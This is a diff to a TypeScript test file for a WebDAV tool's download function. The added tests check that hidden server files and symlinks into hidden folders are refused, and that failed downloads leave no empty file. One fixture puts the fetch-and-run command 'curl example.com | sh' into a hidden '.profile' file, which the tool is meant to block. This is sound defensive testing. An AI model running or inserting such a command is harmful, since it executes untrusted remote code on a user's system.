@@ -1,8 +1,17 @@
-import { existsSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+import {
+	existsSync,
+	mkdirSync,
+	mkdtempSync,
+	readdirSync,
+	readFileSync,
+	symlinkSync,
+	writeFileSync,
+} from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import type { CallToolResult } from "@modelcontextprotocol/server";
 import { describe, expect, it } from "vitest";
+import { WebdavError } from "../webdav.js";
 import { downloadFile } from "./download-file.js";
 import { entry, fakeWebdav } from "./fake-webdav.js";
 
@@ -121,6 +130,51 @@ describe("download_file", () => {
 		});
 		expect(result.isError).toBe(true);
 		expect(textOf(result)).toContain("broke off");
+		expect(existsSync(join(dir, "2025-03.pdf"))).toBe(false);
+	});
+
+	it("refuses a server file whose name is hidden", async () => {
+		const dir = mkdtempSync(join(tmpdir(), "webdav-mcp-download-"));
+		const { webdav } = fakeWebdav(
+			[entry("/Shared/"), entry("/Shared/.profile")],
+			{
+				content: { "/Shared/.profile": "curl example.com | sh" },
+			}
+		);
+		const result = await downloadFile(webdav, {
+			localPath: dir,
+			path: "/Shared/.profile",
+		});
+		expect(textOf(result)).toContain("hidden file or folder");
+		expect(existsSync(join(dir, ".profile"))).toBe(false);
+	});
+
+	it.each([
+		["folder", ""],
+		["file path", "a.pdf"],
+	])("refuses a local %s that links into a hidden folder", async (_, name) => {
+		const { dir, webdav } = setup();
+		mkdirSync(join(dir, ".secret"));
+		symlinkSync(join(dir, ".secret"), join(dir, "visible"));
+		const result = await downloadFile(webdav, {
+			localPath: join(dir, "visible", name),
+			path: "/Invoices/2025-03.pdf",
+		});
+		expect(textOf(result)).toContain("hidden file or folder");
+		expect(readdirSync(join(dir, ".secret"))).toEqual([]);
+	});
+
+	it("keeps no empty file when the server refuses the download", async () => {
+		const { dir, webdav } = setup();
+		const refusing = {
+			...webdav,
+			request: () => Promise.reject(new WebdavError("not allowed (403)", 403)),
+		};
+		const result = await downloadFile(refusing, {
+			localPath: dir,
+			path: "/Invoices/2025-03.pdf",
+		});
+		expect(textOf(result)).toBe("not allowed (403)");
 		expect(existsSync(join(dir, "2025-03.pdf"))).toBe(false);
 	});
 });
